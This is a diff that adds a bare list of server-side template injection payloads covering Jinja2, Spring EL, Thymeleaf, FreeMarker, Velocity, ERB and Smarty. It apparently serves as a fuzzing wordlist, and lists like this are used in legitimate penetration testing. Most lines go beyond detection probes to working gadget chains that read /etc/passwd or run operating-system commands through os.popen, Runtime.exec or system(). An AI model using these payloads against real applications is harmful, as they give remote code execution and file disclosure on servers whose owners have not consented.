@@ -1,0 +1,20 @@
+{{7*7}}
+${7*7}
+{{7*'7'}}
+#{7*7}
+{{config}}
+{{config.items()}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}
+{{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{%print(7*7)%}
+${T(java.lang.Runtime).getRuntime().exec('id')}
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+#set($x=$rt.getRuntime().exec("id"))
+${@java.lang.Runtime@getRuntime().exec("id")}
+*{T(java.lang.Runtime).getRuntime().exec('id')}
+<%= 7*7 %>
+<%= system("id") %>
+{php}echo `id`;{/php}
